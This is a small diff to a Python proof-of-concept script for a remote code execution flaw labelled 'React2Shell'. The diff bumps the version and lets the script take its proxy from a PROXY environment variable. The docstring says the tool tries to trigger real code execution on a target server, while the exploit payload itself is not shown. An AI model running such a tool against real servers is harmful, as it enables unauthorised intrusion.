@@ -3,13 +3,14 @@
 Math-based PoC - Demonstrates code execution with harmless calculation
 This attempts to trigger actual code execution on the server to prove RCE
 
-Version: v2.15
+Version: v2.16
 """
 
 import requests
 import json
 import argparse
 import urllib3
+import os
 import time
 from datetime import datetime
 import socket
@@ -174,12 +175,15 @@ def main():
     
     args = parser.parse_args()
     
+    # Use PROXY environment variable if --proxy not provided
+    proxy = args.proxy or os.environ.get('PROXY')
+    
     print("=" * 60)
     print("Math-based React2Shell PoC")
     print("Demonstrates code execution with harmless calculation")
     print("=" * 60 + "\n")
     
-    result = send_math_poc(args.url, args.endpoint, args.proxy, args.callback)
+    result = send_math_poc(args.url, args.endpoint, proxy, args.callback)
     
     if result:
         print(f"\n{'='*60}")
